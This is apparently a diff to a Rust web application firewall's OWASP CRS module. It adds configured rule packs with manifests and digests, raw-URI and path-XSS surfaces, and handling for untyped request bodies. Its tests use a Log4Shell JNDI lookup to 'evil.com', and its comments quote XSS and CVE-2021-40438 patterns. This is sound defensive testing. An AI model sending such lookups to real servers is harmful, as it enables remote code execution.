@@ -40,7 +40,9 @@ use serde::Deserialize;
 use tracing::{debug, error, info, warn};
 
 use waf_common::content_type_policy;
-use waf_common::{DetectionResult, OwaspConfig, Phase, RequestCtx, ResponseCtx, is_form_urlencoded, split_form_args};
+use waf_common::{
+    DetectionResult, OwaspConfig, Phase, RequestCtx, ResponseCtx, RulePack, is_form_urlencoded, split_form_args,
+};
 
 use super::body_processors;
 use super::content_security::budget::CrsBodyDeadline;
@@ -50,6 +52,11 @@ use crate::audit_log::{AuditLogSink, RuleHit, ScorePhase, ScoreVerdict};
 use crate::engine::BodyWindow;
 
 mod ascii_classes;
+mod pack;
+
+pub use pack::{
+    ManifestFile, PACK_MANIFEST_FILE, PackManifest, RulePackInfo, RulePackSource, RulePackStatus, digest_pack_entries,
+};
 
 /// How many contributing rules are named in the `detail` of a score-triggered
 /// block before the list is elided.
@@ -60,20 +67,18 @@ mod ascii_classes;
 /// explicit in the text, never silent.
 const MAX_NAMED_CONTRIBUTORS: usize = 12;
 
-/// Default on-disk location of the converted CRS rule set.
-const DEFAULT_RULES_DIR: &str = "rules/owasp-crs";
-
 /// Sub-directory of the rule set holding `pm_from_file` wordlists.
-const DATA_SUBDIR: &str = "data";
+pub(crate) const DATA_SUBDIR: &str = "data";
 
 /// Origin label used when rules come from an in-memory YAML string.
 const INLINE_ORIGIN: &str = "<inline yaml>";
 
-/// Origin label for the compiled-in fallback rule set.
-const EMBEDDED_ORIGIN: &str = "<embedded fallback>";
+/// Origin label for the compiled-in minimal rule set.
+const EMBEDDED_ORIGIN: &str = "<embedded minimal pack>";
 
-// ── Minimal embedded fallback rules ──────────────────────────────────────────
-// Used when the rules/owasp-crs/ directory cannot be found at runtime.
+// ── Minimal embedded rules ────────────────────────────────────────────────────
+// Used only when `[owasp] rule_pack = "minimal"` selects them (A10); a missing
+// or broken rule pack directory is never replaced by them.
 
 const EMBEDDED_RULES_YAML: &str = r#"
 version: "1.0"
@@ -447,8 +452,9 @@ pub struct LoadSummary {
     pub rejected: Vec<RejectedRule>,
     /// Sources that failed to read/parse (their rules are entirely absent).
     pub source_errors: Vec<SourceError>,
-    /// `true` when the minimal compiled-in rule set was used instead of the
-    /// on-disk CRS.
+    /// `true` when the minimal compiled-in rule set is loaded. Since A10 that
+    /// only happens when `[owasp] rule_pack = "minimal"` selects it; the
+    /// field keeps its name for the admin API.
     pub used_embedded_fallback: bool,
     /// Rules whose `severity:` was absent or not a name this engine knows.
     ///
@@ -674,8 +680,8 @@ impl Surfaces {
     const HEADER_VALUES: u32 = 1 << 4;
     const USER_AGENT: u32 = 1 << 5;
     const REFERER: u32 = 1 << 6;
-    /// `REQUEST_URI_RAW` / `REQUEST_LINE`: the URI as received, before the
-    /// parser percent-decodes it.
+    /// `REQUEST_URI_RAW` / `REQUEST_LINE`: the URI as received, query
+    /// included, before the parser percent-decodes it.
     const PATH_RAW: u32 = 1 << 7;
     /// `ARGS_GET`: each query-string parameter **value**, decoded.
     const ARGS_GET: u32 = 1 << 8;
@@ -697,10 +703,18 @@ impl Surfaces {
     const XML_TEXT: u32 = 1 << 16;
     /// `XML://@*`: each attribute value of a body parsed as XML.
     const XML_ATTRS: u32 = 1 << 17;
+    /// `REQUEST_FILENAME` as the CRS XSS rules tagged `xss-perf-disable` read
+    /// it: the decoded path, unless it is *plain*. Upstream rule 941010 runs
+    /// `ctl:ruleRemoveTargetByTag=xss-perf-disable;REQUEST_FILENAME` when the
+    /// path holds only the bytes of `@validateByteRange
+    /// 20,45-47,48-57,65-90,95,97-122` (letters, digits, `-./_` and 0x14), so
+    /// `/manual/document.cookie` is not an XSS payload while
+    /// `/<script>` still is (B04). See [`RequestView::path_is_plain`].
+    const PATH_XSS: u32 = 1 << 18;
     /// How many surface bits are declared above (bits `0..DECLARED_BITS`).
     /// Raise it together with a new bit; the assertion below fails until every
     /// declared bit has a side and a name.
-    const DECLARED_BITS: u32 = 18;
+    const DECLARED_BITS: u32 = 19;
     /// Every declared surface bit, whether or not a rule file can name it.
     const DECLARED: u32 = (1 << Self::DECLARED_BITS) - 1;
 
@@ -714,6 +728,7 @@ impl Surfaces {
     /// values are a function of the head alone, which is what lets
     /// [`RuleSplit`] evaluate them once per request.
     const HEAD_SIDE: u32 = Self::PATH
+        | Self::PATH_XSS
         | Self::PATH_RAW
         | Self::QUERY
         | Self::ARGS_GET
@@ -741,8 +756,9 @@ impl Surfaces {
     /// ARGS_POST`); the aggregate spellings come first so the converter's
     /// canonicaliser prefers them and there is exactly one spelling per
     /// meaning.
-    const NAMED: [(&'static str, u32); 20] = [
+    const NAMED: [(&'static str, u32); 21] = [
         ("path", Self::PATH),
+        ("path_xss", Self::PATH_XSS),
         ("path_raw", Self::PATH_RAW),
         ("query", Self::QUERY),
         ("args", Self::ARGS),
@@ -939,7 +955,9 @@ enum Field {
     /// `REQUEST_URI` / `REQUEST_FILENAME` / `REQUEST_BASENAME` / `PATH_INFO` —
     /// the path as the parser decoded it.
     Path,
-    /// `REQUEST_URI_RAW` / `REQUEST_LINE` — the path exactly as received.
+    /// `REQUEST_URI_RAW` / `REQUEST_LINE` — the request target exactly as
+    /// received: the path, then `?` and the raw query when there is one
+    /// ([`RequestView::uri_raw`]).
     ///
     /// Kept apart from [`Self::Path`] because CRS depends on the difference:
     /// CRS-920610 flags a raw `#` in the URI and must not see a legitimately
@@ -1084,7 +1102,9 @@ impl Field {
             // are only populated when the XML body processor ran, so they live
             // in the surface bitset next to the other body-derived surfaces.
             | "xml_text"
-            | "xml_attrs" => Self::Multi(Surfaces::parse(name)?),
+            | "xml_attrs"
+            // `REQUEST_FILENAME` of the rules CRS-941010 may exempt from it.
+            | "path_xss" => Self::Multi(Surfaces::parse(name)?),
             // Composite surface list, e.g. `args+cookies`.  Requires a `+` so a
             // single-surface rule keeps using its dedicated field and there is
             // exactly one spelling per meaning.
@@ -1173,7 +1193,7 @@ impl Field {
             Self::Named(named) if self.is_scalar() => named.names.first().and_then(|n| header(n)),
             Self::Method => Some(Cow::Borrowed(ctx.method.as_str())),
             Self::Path => Some(Cow::Borrowed(view.path.as_ref())),
-            Self::PathRaw => Some(Cow::Borrowed(ctx.path.as_str())),
+            Self::PathRaw => Some(Cow::Borrowed(view.uri_raw.as_ref())),
             Self::Query => Some(Cow::Borrowed(view.query.as_ref())),
             Self::Body => Some(Cow::Borrowed(view.body.as_ref())),
             Self::ContentLength => Some(Cow::Owned(ctx.content_length.to_string())),
@@ -1287,11 +1307,11 @@ impl Field {
                 out.push(Cow::Borrowed(value.as_str()));
             }
         };
-        if s.has(Surfaces::PATH) {
+        if s.has(Surfaces::PATH) || (s.has(Surfaces::PATH_XSS) && !view.path_is_plain()) {
             out.push(Cow::Borrowed(view.path.as_ref()));
         }
         if s.has(Surfaces::PATH_RAW) {
-            out.push(Cow::Borrowed(ctx.path.as_str()));
+            out.push(Cow::Borrowed(view.uri_raw.as_ref()));
         }
         if s.has(Surfaces::QUERY) {
             out.push(Cow::Borrowed(view.query.as_ref()));
@@ -1396,8 +1416,9 @@ impl Field {
         let ctx = view.ctx;
         let header =
             |name: &str, f: &mut dyn FnMut(&str) -> bool| ctx.headers.get(name).is_some_and(|v| test_head_value(f, v));
-        (s.has(Surfaces::PATH) && test_head_value(f, &view.path))
-            || (s.has(Surfaces::PATH_RAW) && test_head_value(f, &ctx.path))
+        ((s.has(Surfaces::PATH) || (s.has(Surfaces::PATH_XSS) && !view.path_is_plain()))
+            && test_head_value(f, &view.path))
+            || (s.has(Surfaces::PATH_RAW) && test_head_value(f, &view.uri_raw))
             || (s.has(Surfaces::QUERY) && test_head_value(f, &view.query))
             || (view.body_surface_applies(s) && f(&view.body))
             || (s.has(Surfaces::XML_TEXT) && !view.xml().text.is_empty() && f(&view.xml().text))
@@ -1414,6 +1435,21 @@ impl Field {
             || (s.has(Surfaces::HEADER_VALUES) && ctx.headers.values().any(|v| test_head_value(f, v)))
             || (s.has(Surfaces::USER_AGENT) && header("user-agent", &mut *f))
             || (s.has(Surfaces::REFERER) && header("referer", &mut *f))
+    }
+}
+
+/// `REQUEST_URI_RAW` of `ctx`: the raw path, then `?` and the raw query when
+/// it is not empty.
+///
+/// The query ends at a `#`: the gateway's HTTP parser cuts the fragment off
+/// before a request reaches the engine, and a caller that builds a context
+/// with one gets the same request target the parser would have produced.
+fn uri_raw(ctx: &RequestCtx) -> Cow<'_, str> {
+    let query = ctx.query.split_once('#').map_or(ctx.query.as_str(), |(query, _)| query);
+    if query.is_empty() {
+        Cow::Borrowed(ctx.path.as_str())
+    } else {
+        Cow::Owned(format!("{}?{query}", ctx.path))
     }
 }
 
@@ -1617,6 +1653,11 @@ struct RequestView<'a> {
     /// place.  Per-parameter `ARGS` members come from [`Self::args_get`]
     /// instead.
     query: Cow<'a, str>,
+    /// `REQUEST_URI_RAW`: the raw path, then `?` and the raw query when the
+    /// request has one ([`uri_raw`]). Upstream's variable is the whole
+    /// request target; the path alone left CRS-921240's `/?unix:…|http://…`
+    /// (CVE-2021-40438), which lives in the query, unread (B04).
+    uri_raw: Cow<'a, str>,
     /// `REQUEST_BODY`: the body preview as lossy UTF-8, then percent- and
     /// `+`-decoded.  A multipart envelope is reduced first to its text and the
     /// parts that are *parameters*, file contents left out (see
@@ -1629,13 +1670,27 @@ struct RequestView<'a> {
     /// aside for the fields that read `ARGS_POST` (see
     /// [`Self::body_surface_applies`]).
     body_is_form: bool,
+    /// `true` when the body has no `Content-Type` and is text (B-undeclared):
+    /// no processor claims it upstream, which leaves it to `REQUEST_BODY`
+    /// only, and the rules that read just parameters, headers and cookies —
+    /// CRS-944150's `Log4Shell` lookup among them — never saw it. Such a body
+    /// is read as one anonymous `ARGS_POST` member as well, unless a JSON
+    /// document opened in it. In the body phase the engine decides it from
+    /// the request's body class ([`body_processors::StructuredWindow::undeclared_text`]),
+    /// so an opaque (binary) body stays out; a caller without request state
+    /// uses the same test on its one buffer: an untyped body other than a
+    /// `POST`'s is binary when it holds a NUL byte.
+    undeclared_text: bool,
+    /// Set when [`Self::args_post`] read the body as that anonymous member.
+    body_member: Cell<bool>,
     /// `XML:/*` and `XML://@*`, from the XML body processor.
     ///
     /// Built on first use and empty for every content type upstream would not
     /// have handed to that processor, which is the whole point of the surface:
     /// a JSON or plain-text body populates no `XML:` variable upstream and
-    /// populates none here.
-    xml: OnceCell<body_processors::XmlBody>,
+    /// populates none here. Paired with
+    /// [`body_processors::StructuredWindow::xml_parsed`].
+    xml: OnceCell<(body_processors::XmlBody, bool)>,
     /// `ARGS_GET` / `ARGS_GET_NAMES`, split from the **raw** query string and
     /// then decoded member by member, plus the JSON-unescaped copies
     /// ([`ArgList`]).  Built on first use: a rule set with no argument rules
@@ -1709,6 +1764,7 @@ struct RequestView<'a> {
 struct WindowMembers {
     args: Cell<Vec<(String, String)>>,
     xml: Cell<Option<body_processors::XmlBody>>,
+    xml_parsed: bool,
 }
 
 impl<'a> RequestView<'a> {
@@ -1732,10 +1788,18 @@ impl<'a> RequestView<'a> {
         at: Option<BodyWindow>,
     ) -> Self {
         let content_type = ctx.headers.get("content-type").map(String::as_str);
+        let undeclared_text = window.as_ref().map_or_else(
+            || {
+                content_type.is_none_or(|value| body_processors::media_type(value).is_empty())
+                    && (super::body_policy::is_post(&ctx.method) || !ctx.body_preview.contains(&0))
+            },
+            |window| window.undeclared_text,
+        );
         let (scanned, structured) = window.map_or((None, None), |window| {
             let members = WindowMembers {
                 args: Cell::new(window.args),
                 xml: Cell::new(window.xml),
+                xml_parsed: window.xml_parsed,
             };
             (window.multipart, Some(members))
         });
@@ -1776,8 +1840,11 @@ impl<'a> RequestView<'a> {
             response: None,
             path: percent_decode(&ctx.path, Plus::IsLiteral),
             query: percent_decode(&ctx.query, Plus::IsSpace),
+            uri_raw: uri_raw(ctx),
             body,
             body_is_form: is_form_urlencoded(content_type),
+            undeclared_text,
+            body_member: Cell::new(false),
             xml: OnceCell::new(),
             args_get: OnceCell::new(),
             args_post,
@@ -1794,14 +1861,23 @@ impl<'a> RequestView<'a> {
     /// The XML body processor's output, parsed at most once per request and
     /// only for a `Content-Type` upstream would have routed to it.
     fn xml(&self) -> &body_processors::XmlBody {
+        &self.xml_state().0
+    }
+
+    /// Whether the XML body processor parsed this body cleanly (see
+    /// [`body_processors::StructuredWindow::xml_parsed`]).
+    fn xml_parsed(&self) -> bool {
+        self.xml_state().1
+    }
+
+    fn xml_state(&self) -> &(body_processors::XmlBody, bool) {
         self.xml.get_or_init(|| {
             if let Some(window) = &self.structured {
-                return window.xml.take().unwrap_or_default();
+                return (window.xml.take().unwrap_or_default(), window.xml_parsed);
             }
             let content_type = self.ctx.headers.get("content-type").map(String::as_str);
-            body_processors::scan_whole(content_type, &self.ctx.body_preview)
-                .xml
-                .unwrap_or_default()
+            let whole = body_processors::scan_whole(content_type, &self.ctx.body_preview);
+            (whole.xml.unwrap_or_default(), whole.xml_parsed)
         })
     }
 
@@ -1878,7 +1954,8 @@ impl<'a> RequestView<'a> {
     ///
     /// A body no processor claims contributes nothing here, which is exactly
     /// when upstream's CRS-901340 forces `REQUEST_BODY` instead — the surface
-    /// [`Self::body`] carries.
+    /// [`Self::body`] carries — except a body with no `Content-Type` at all
+    /// that is text: it is one anonymous member ([`Self::undeclared_text`]).
     ///
     /// Every processor's members are followed by their JSON-unescaped copies
     /// ([`ArgList`]).
@@ -1892,6 +1969,17 @@ impl<'a> RequestView<'a> {
             // A JSON body, routed by its type or sniffed by its first byte. An
             // urlencoded body that is really JSON gets both processors.
             args.extend(self.json_members().into_iter().map(|(name, value)| Arg { name, value }));
+            // An untyped text body no processor claimed: one anonymous member,
+            // decoded as `REQUEST_BODY` is. A name would put its line breaks
+            // in `ARGS_NAMES`, where CRS-921150 reads them as header
+            // injection.
+            if self.undeclared_text && args.is_empty() && !self.body.is_empty() {
+                args.push(Arg {
+                    name: String::new(),
+                    value: self.body.clone().into_owned(),
+                });
+                self.body_member.set(true);
+            }
             ArgList::new(args)
         })
     }
@@ -1904,6 +1992,17 @@ impl<'a> RequestView<'a> {
         }
         let content_type = self.ctx.headers.get("content-type").map(String::as_str);
         body_processors::scan_whole(content_type, &self.ctx.body_preview).args
+    }
+
+    /// Whether the decoded path is *plain* in the sense of upstream rule
+    /// 941010: every byte is in `@validateByteRange
+    /// 20,45-47,48-57,65-90,95,97-122` (0x14, `-./`, digits, letters, `_`).
+    /// Such a path is no target of the [`Surfaces::PATH_XSS`] rules. The
+    /// range is upstream's as written, `20` (0x14, not a space) included.
+    fn path_is_plain(&self) -> bool {
+        self.path
+            .bytes()
+            .all(|b| matches!(b, 0x14 | b'-' | b'.' | b'/' | b'0'..=b'9' | b'A'..=b'Z' | b'_' | b'a'..=b'z'))
     }
 
     /// Whether the whole-`body` surface contributes a value for the field
@@ -1924,8 +2023,36 @@ impl<'a> RequestView<'a> {
     /// handful whose variable list really is the whole request (`all`), and
     /// narrowing what *those* see is a separate decision with its own
     /// evidence — not a side effect of fixing the XML surface.
-    const fn body_surface_applies(&self, surfaces: Surfaces) -> bool {
-        surfaces.has(Surfaces::BODY) && !(self.body_is_form && surfaces.has(Surfaces::ARGS_POST))
+    ///
+    /// An untyped text body read as one anonymous `ARGS_POST` member
+    /// ([`Self::undeclared_text`]) stands aside the same way: the member is
+    /// the same decoded text.
+    ///
+    /// So does a body the XML processor parsed cleanly, for a field that also
+    /// names `XML:/*` or `XML://@*` (B04): upstream leaves `REQUEST_BODY`
+    /// empty for every body rule 200000 hands to that processor, and the XML
+    /// surfaces already carry its text and attribute values. Read as one
+    /// blob, the body also exposed element and attribute *names*, which is
+    /// how `<java.lang.Runtime/>` as a tag name tripped CRS-944100. A body
+    /// sniffed as XML, one with a second reading and one that met an
+    /// uninspectable condition keep the blob, as do the fields without an
+    /// XML surface (CRS-920/931 read `REQUEST_BODY` alone).
+    fn body_surface_applies(&self, surfaces: Surfaces) -> bool {
+        if !surfaces.has(Surfaces::BODY) {
+            return false;
+        }
+        if surfaces.has(Surfaces::XML_TEXT | Surfaces::XML_ATTRS) && !self.body.is_empty() && self.xml_parsed() {
+            return false;
+        }
+        if !surfaces.has(Surfaces::ARGS_POST) || !(self.body_is_form || self.undeclared_text) {
+            return true;
+        }
+        if self.body_is_form {
+            return false;
+        }
+        // Whether the member was added is known once the members are built.
+        let _ = self.args_post();
+        !self.body_member.get()
     }
 
     /// `value` with `chain` applied, reusing this request's earlier answer for
@@ -4586,6 +4713,7 @@ impl Loader {
             }
         }
         let by_id = build_rule_index(&rules, &response_rules);
+        let pack = RulePackInfo::inline(&self.summary, rules.len().saturating_add(response_rules.len()));
         OWASPCheck {
             rules,
             response_rules,
@@ -4594,6 +4722,7 @@ impl Loader {
             by_id,
             overrides: ArcSwapOption::empty(),
             summary: self.summary,
+            pack,
             scoring: AnomalyScoring::default(),
             audit: None,
             generation: NEXT_GENERATION.fetch_add(1, Ordering::Relaxed),
@@ -4741,6 +4870,9 @@ pub struct OWASPCheck {
     /// header of `checks/bot.rs` for why this is an `ArcSwap` and not a lock.
     overrides: ArcSwapOption<OverrideSnapshot>,
     summary: LoadSummary,
+    /// Where the rules came from, their digest, and whether the pack is what
+    /// the configuration asked for (A10).
+    pack: RulePackInfo,
     /// Severity weights and the blocking threshold. Defaults to the upstream
     /// CRS v4.25.0 numbers; [`Self::with_config`] replaces them from the TOML.
     scoring: AnomalyScoring,
@@ -4759,54 +4891,50 @@ pub struct OWASPCheck {
 static NEXT_GENERATION: AtomicU64 = AtomicU64::new(0);
 
 impl OWASPCheck {
-    /// Create by loading rules from `rules/owasp-crs/` relative to the
-    /// current working directory.
+    /// Load the rule pack `cfg` selects and apply its scoring and policy
+    /// settings — the one constructor the engine and the CLI use (A10).
     ///
-    /// # Degradation policy
+    /// `rule_pack = "crs"` reads the directory at `cfg.rules_dir`, which
+    /// `waf_common::load_config` has already resolved against the
+    /// configuration file; the working directory plays no part. A directory
+    /// that is not configured, cannot be read, or yields no rule leaves the
+    /// CRS **empty** — it is not replaced by the minimal pack — and the pack
+    /// reports [`RulePackStatus::Missing`], which the readiness probe turns
+    /// into 503. The other ~17 detection phases keep running either way, so a
+    /// configuration defect is loud but never an outage. `rule_pack =
+    /// "minimal"` is the only way to get the minimal pack.
     ///
-    /// The check is one of ~18 detection phases in front of customer traffic,
-    /// and this constructor is infallible by construction (the engine builds
-    /// it during startup wiring), so a broken rule set must not translate into
-    /// "block every request" — that would turn a configuration defect into a
-    /// total outage while the other phases still work.  Instead the load is
-    /// *loud*: unreadable sources are `ERROR`, rejected rules are `WARN` with
-    /// their ids, and [`LoadSummary::is_degraded`] exposes the state for
-    /// health reporting.  When the directory yields zero enforceable rules the
-    /// minimal embedded set is substituted (strictly better than none) and the
-    /// substitution is logged at `ERROR` and recorded in the summary.
-    pub fn new() -> Self {
-        let dir = Path::new(DEFAULT_RULES_DIR);
-        if !dir.is_dir() {
-            warn!(
-                "{DEFAULT_RULES_DIR}/ not found; using the minimal embedded OWASP rule set — \
-                 full CRS coverage is NOT active"
-            );
-            return Self::embedded_fallback(LoadSummary::default());
-        }
-
-        let loaded = Self::from_directory(dir);
-        if loaded.rule_count() > 0 {
-            return loaded;
-        }
-
-        error!(
-            "{DEFAULT_RULES_DIR}/ exists but produced 0 enforceable rules ({} declared, {} rejected, \
-             {} unreadable source(s)); substituting the minimal embedded rule set — CRS coverage is effectively OFF",
-            loaded.summary.attempted,
-            loaded.summary.rejected.len(),
-            loaded.summary.source_errors.len()
+    /// The pack's identity — path, digest, compiled and rejected counts,
+    /// status — is written to the log here.
+    pub fn from_config(cfg: &OwaspConfig) -> Self {
+        let check = match cfg.rule_pack {
+            RulePack::Minimal => Self::minimal(),
+            RulePack::Crs => cfg
+                .rules_dir
+                .as_deref()
+                .map_or_else(Self::unconfigured, Self::from_directory),
+        };
+        check.pack.announce(
+            check.request_rule_count(),
+            check.response_rule_count(),
+            check.summary.rejected.len(),
         );
-        Self::embedded_fallback(loaded.summary)
+        check.with_config(cfg)
     }
 
-    /// Compile the embedded rule set, carrying `prior` diagnostics forward so
-    /// the failed on-disk attempt stays visible in [`Self::load_summary`].
-    fn embedded_fallback(prior: LoadSummary) -> Self {
+    /// The minimal pack compiled into the binary: three rules (a method
+    /// allowlist, a 10 MB body ceiling and `Log4Shell`), no CRS coverage.
+    pub fn minimal() -> Self {
         let mut check = Self::from_yaml_at(EMBEDDED_RULES_YAML, EMBEDDED_ORIGIN, None);
         check.summary.used_embedded_fallback = true;
-        check.summary.attempted = check.summary.attempted.saturating_add(prior.attempted);
-        check.summary.rejected.extend(prior.rejected);
-        check.summary.source_errors.extend(prior.source_errors);
+        check.pack = RulePackInfo::minimal(EMBEDDED_RULES_YAML);
+        check
+    }
+
+    /// No rule pack configured: an empty CRS, reported missing.
+    fn unconfigured() -> Self {
+        let mut check = Loader::new(None).finish("<no rule pack configured>");
+        check.pack = RulePackInfo::unconfigured();
         check
     }
 
@@ -4837,7 +4965,14 @@ impl OWASPCheck {
             Err(err) => loader.push_source_error(dir.display().to_string(), err.to_string()),
         }
 
-        loader.finish(&dir.display().to_string())
+        let mut check = loader.finish(&dir.display().to_string());
+        check.pack = RulePackInfo::directory(
+            dir,
+            &check.summary,
+            check.request_rule_count(),
+            check.response_rule_count(),
+        );
+        check
     }
 
     /// Create from a YAML string (single-document, `RuleSet` format).
@@ -4861,8 +4996,9 @@ impl OWASPCheck {
         loader.finish(origin)
     }
 
-    /// Try to load from a single YAML file, falling back to defaults on error.
-    pub fn from_file_or_default(path: &Path) -> Self {
+    /// Load a single YAML rule file. An unreadable file is recorded as a
+    /// source error and yields an empty rule set; nothing is substituted.
+    pub fn from_file(path: &Path) -> Self {
         match std::fs::read_to_string(path) {
             Ok(content) => {
                 debug!("Loading OWASP rules from {}", path.display());
@@ -4873,11 +5009,9 @@ impl OWASPCheck {
                 )
             }
             Err(e) => {
-                warn!(
-                    "Cannot read OWASP rule file {} ({e}); falling back to the default rule set",
-                    path.display()
-                );
-                Self::new()
+                let mut loader = Loader::new(None);
+                loader.push_source_error(path.display().to_string(), e.to_string());
+                loader.finish(&path.display().to_string())
             }
         }
     }
@@ -4907,6 +5041,11 @@ impl OWASPCheck {
     /// reasons and affected rule ids, and unreadable sources.
     pub const fn load_summary(&self) -> &LoadSummary {
         &self.summary
+    }
+
+    /// The identity and status of the loaded rule pack (A10).
+    pub const fn pack(&self) -> &RulePackInfo {
+        &self.pack
     }
 
     // ── Operator overrides ────────────────────────────────────────────────────
@@ -5449,12 +5588,6 @@ fn leading_contributor<'a, 'r>(contributions: &'a [Contribution<'r>]) -> Option<
         Some(best) if best.score >= candidate.score => Some(best),
         _ => Some(candidate),
     })
-}
-
-impl Default for OWASPCheck {
-    fn default() -> Self {
-        Self::new()
-    }
 }
 
 impl Check for OWASPCheck {
@@ -6277,15 +6410,15 @@ mod tests {
     }
 
     #[test]
-    fn test_invalid_method_blocked() {
-        let checker = OWASPCheck::new();
+    fn minimal_pack_blocks_an_invalid_method() {
+        let checker = OWASPCheck::minimal();
         let ctx = make_ctx("FOOBAR", "/", 0);
         assert!(checker.check(&ctx).is_some(), "FOOBAR method should be blocked");
     }
 
     #[test]
-    fn test_valid_method_allowed() {
-        let checker = OWASPCheck::new();
+    fn minimal_pack_allows_the_standard_methods() {
+        let checker = OWASPCheck::minimal();
         for method in &["GET", "POST", "PUT", "DELETE", "PATCH", "HEAD", "OPTIONS"] {
             let ctx = make_ctx(method, "/", 0);
             assert!(
@@ -6296,15 +6429,15 @@ mod tests {
     }
 
     #[test]
-    fn test_large_body_blocked() {
-        let checker = OWASPCheck::new();
+    fn minimal_pack_blocks_a_large_body() {
+        let checker = OWASPCheck::minimal();
         let ctx = make_ctx("POST", "/upload", 11 * 1024 * 1024); // 11 MB
         assert!(checker.check(&ctx).is_some(), "11MB body should be blocked");
     }
 
     #[test]
-    fn test_log4shell_blocked() {
-        let checker = OWASPCheck::new();
+    fn minimal_pack_blocks_log4shell() {
+        let checker = OWASPCheck::minimal();
         let mut ctx = make_ctx("GET", "/", 0);
         ctx.path = "${jndi:ldap://evil.com/a}".into();
         assert!(checker.check(&ctx).is_some());
@@ -6839,17 +6972,179 @@ rules:
         assert!(summary.is_degraded());
     }
 
+    /// A10: the minimal pack is what `minimal()` loads, and it says so.
     #[test]
-    fn embedded_fallback_is_flagged_in_the_summary() {
-        // Tests run from the crate directory, where `rules/owasp-crs/` does not
-        // exist, so `new()` takes the embedded-fallback path.
-        let checker = OWASPCheck::new();
-        assert!(checker.rule_count() > 0, "fallback must still enforce something");
+    fn minimal_pack_is_flagged_in_the_summary_and_the_pack() {
+        let checker = OWASPCheck::minimal();
+        assert_eq!(checker.rule_count(), 3, "the minimal pack has three rules");
+        assert!(checker.load_summary().used_embedded_fallback);
+        assert_eq!(checker.pack().status, RulePackStatus::Minimal);
+        assert_eq!(checker.pack().source, RulePackSource::Minimal);
         assert!(
-            checker.load_summary().used_embedded_fallback,
-            "fallback substitution must be visible in the summary"
+            checker
+                .pack()
+                .digest
+                .as_deref()
+                .is_some_and(|d| d.starts_with("sha256:"))
         );
-        assert!(checker.load_summary().is_degraded());
+        assert!(
+            checker.pack().is_ready(false),
+            "an explicitly selected minimal pack is ready"
+        );
+    }
+
+    /// A10: a missing pack directory is an empty CRS reported missing, never
+    /// the minimal pack, and the path that was tried is in the problems.
+    #[test]
+    fn a_missing_pack_directory_is_not_replaced_by_the_minimal_pack() {
+        let missing = Path::new(env!("CARGO_MANIFEST_DIR")).join("does-not-exist-owasp-rules");
+        let checker = OWASPCheck::from_config(&OwaspConfig {
+            rules_dir: Some(missing.clone()),
+            ..OwaspConfig::default()
+        });
+        assert_eq!(checker.rule_count(), 0, "no substitute rules");
+        assert!(!checker.load_summary().used_embedded_fallback);
+        let pack = checker.pack();
+        assert_eq!(pack.status, RulePackStatus::Missing);
+        assert_eq!(pack.path.as_deref(), Some(missing.as_path()));
+        assert!(
+            pack.problems.iter().any(|p| p.contains(&missing.display().to_string())),
+            "{:?}",
+            pack.problems
+        );
+        assert!(
+            !pack.is_ready(false) && !pack.is_ready(true),
+            "a missing pack is never ready"
+        );
+    }
+
+    /// A10: with no directory configured (no configuration file was loaded)
+    /// nothing is read from the working directory.
+    #[test]
+    fn an_unconfigured_pack_is_missing() {
+        let checker = OWASPCheck::from_config(&OwaspConfig::default());
+        assert_eq!(checker.rule_count(), 0);
+        assert_eq!(checker.pack().status, RulePackStatus::Missing);
+        assert_eq!(checker.pack().source, RulePackSource::Unconfigured);
+    }
+
+    /// A10: `rule_pack = "minimal"` selects the minimal pack whatever
+    /// `rules_dir` says.
+    #[test]
+    fn the_minimal_pack_is_selected_by_configuration() {
+        let checker = OWASPCheck::from_config(&OwaspConfig {
+            rule_pack: waf_common::RulePack::Minimal,
+            rules_dir: Some(crs_dir()),
+            ..OwaspConfig::default()
+        });
+        assert_eq!(checker.rule_count(), 3);
+        assert_eq!(checker.pack().status, RulePackStatus::Minimal);
+    }
+
+    /// A10: the shipped pack meets its manifest, carries a stable digest, and
+    /// its three engine-limit rejections do not degrade it.
+    #[test]
+    fn the_shipped_pack_is_complete_against_its_manifest() {
+        let checker = OWASPCheck::from_directory(&crs_dir());
+        let pack = checker.pack();
+        assert_eq!(pack.status, RulePackStatus::Complete, "{:?}", pack.problems);
+        let manifest = pack.manifest.as_ref().expect("the shipped pack has a manifest");
+        assert_eq!(manifest.declared, checker.load_summary().attempted);
+        assert_eq!(manifest.request_rules, checker.request_rule_count());
+        assert_eq!(manifest.response_rules, checker.response_rule_count());
+        let again = OWASPCheck::from_directory(&crs_dir());
+        assert_eq!(pack.digest, again.pack().digest, "the digest is deterministic");
+        assert!(pack.files > 20, "sources, wordlists and the manifest are covered");
+    }
+
+    /// Scratch pack directory for the A10 tests, removed on drop.
+    struct ScratchPack(PathBuf);
+
+    impl ScratchPack {
+        fn new(name: &str) -> Self {
+            let dir = std::env::temp_dir().join(format!("prx-waf-pack-{name}-{}", std::process::id()));
+            let _ = std::fs::remove_dir_all(&dir);
+            std::fs::create_dir_all(&dir).expect("scratch pack dir");
+            Self(dir)
+        }
+
+        fn write(&self, name: &str, text: &str) {
+            std::fs::write(self.0.join(name), text).expect("write scratch pack file");
+        }
+    }
+
+    impl Drop for ScratchPack {
+        fn drop(&mut self) {
+            let _ = std::fs::remove_dir_all(&self.0);
+        }
+    }
+
+    /// A10: a pack that lost rules against its manifest, one without a
+    /// manifest, and one with a broken source are degraded; the operator's
+    /// `ready_when_degraded` decides readiness, and editing a file changes
+    /// the digest.
+    #[test]
+    fn incomplete_packs_are_degraded() {
+        let one_rule = single_rule_yaml("path", "contains", "evil");
+        let manifest = "name = \"scratch\"\ndeclared = 2\nrequest_rules = 2\nresponse_rules = 0\n";
+
+        let short = ScratchPack::new("short");
+        short.write("a.yaml", &one_rule);
+        short.write(PACK_MANIFEST_FILE, manifest);
+        let checker = OWASPCheck::from_directory(&short.0);
+        let pack = checker.pack();
+        assert_eq!(checker.rule_count(), 1);
+        assert_eq!(pack.status, RulePackStatus::Degraded);
+        assert!(
+            pack.problems.iter().any(|p| p.contains("expects at least 2")),
+            "{:?}",
+            pack.problems
+        );
+        assert!(!pack.is_ready(false));
+        assert!(pack.is_ready(true));
+        let before = pack.digest.clone();
+        short.write("a.yaml", &one_rule.replace("evil", "wicked"));
+        assert_ne!(
+            OWASPCheck::from_directory(&short.0).pack().digest,
+            before,
+            "content is in the digest"
+        );
+
+        let unlisted = ScratchPack::new("unlisted");
+        unlisted.write("a.yaml", &one_rule);
+        let pack = OWASPCheck::from_directory(&unlisted.0).pack().clone();
+        assert_eq!(pack.status, RulePackStatus::Degraded);
+        assert!(
